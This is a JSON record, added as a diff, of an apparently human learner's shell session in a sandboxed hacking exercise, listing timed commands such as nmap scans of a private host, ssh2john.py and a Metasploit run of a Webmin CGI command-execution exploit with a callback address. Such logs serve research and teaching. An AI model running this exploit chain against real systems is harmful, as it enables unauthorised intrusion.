@@ -1,0 +1,281 @@
+{
+ "session_id": "svabensky-Locust_3302_2022-05-04_sandbox-696-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1651668391.676,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "sis\\s\\s",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "s",
+   "t_start": 0.17599987983703613,
+   "t_enter": 0.17599987983703613,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "ls",
+   "t_start": 62.037999868392944,
+   "t_enter": 62.037999868392944,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "nmap",
+   "t_start": 79.73999977111816,
+   "t_enter": 79.73999977111816,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "ipconfig",
+   "t_start": 128.38699984550476,
+   "t_enter": 128.38699984550476,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "ping 172.18.1.5",
+   "t_start": 161.4409999847412,
+   "t_enter": 161.4409999847412,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "nmap",
+   "t_start": 214.2979998588562,
+   "t_enter": 214.2979998588562,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "nmap 172.18.1.5",
+   "t_start": 225.9909999370575,
+   "t_enter": 225.9909999370575,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "nmap 172.18.1.5",
+   "t_start": 258.4189999103546,
+   "t_enter": 258.4189999103546,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "nmap help -sV",
+   "t_start": 634.0919997692108,
+   "t_enter": 634.0919997692108,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "nmap --help -sV",
+   "t_start": 648.3529999256134,
+   "t_enter": 648.3529999256134,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "nmap -sV 172.18.1.5",
+   "t_start": 717.1799998283386,
+   "t_enter": 717.1799998283386,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "nmap -sV 172.18.1.5 -p 10000",
+   "t_start": 762.0499999523163,
+   "t_enter": 762.0499999523163,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "nmap -sV 172.18.1.5 -p 10000",
+   "t_start": 777.8719999790192,
+   "t_enter": 777.8719999790192,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "ls",
+   "t_start": 982.742999792099,
+   "t_enter": 982.742999792099,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "vim ssh2john.py",
+   "t_start": 1009.5349998474121,
+   "t_enter": 1009.5349998474121,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "ls",
+   "t_start": 1011.2039999961853,
+   "t_enter": 1011.2039999961853,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "cd ..",
+   "t_start": 1017.2599999904633,
+   "t_enter": 1017.2599999904633,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "ls",
+   "t_start": 1018.6559998989105,
+   "t_enter": 1018.6559998989105,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "cd",
+   "t_start": 1198.9429998397827,
+   "t_enter": 1198.9429998397827,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "msfconsole",
+   "t_start": 2510.661999940872,
+   "t_enter": 2510.661999940872,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "msfcli exploit/unix/webapp/webmin_show_cgi_exec RHOST=172.18.1.5 RPORT=10000 LHOST=10.1.135.83",
+   "t_start": 2687.9329998493195,
+   "t_enter": 2687.9329998493195,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "msfconsole",
+   "t_start": 2997.2519998550415,
+   "t_enter": 2997.2519998550415,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "msfconsole",
+   "t_start": 3521.3069999217987,
+   "t_enter": 3521.3069999217987,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "nmap",
+   "t_start": 3581.6589999198914,
+   "t_enter": 3581.6589999198914,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "msfconsole",
+   "t_start": 4850.728999853134,
+   "t_enter": 4850.728999853134,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "ls",
+   "t_start": 4852.351999998093,
+   "t_enter": 4852.351999998093,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "> ssh.txt",
+   "t_start": 4945.346999883652,
+   "t_enter": 4945.346999883652,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "ls",
+   "t_start": 4948.417999982834,
+   "t_enter": 4948.417999982834,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "vim ssh.txt",
+   "t_start": 5057.485999822617,
+   "t_enter": 5057.485999822617,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
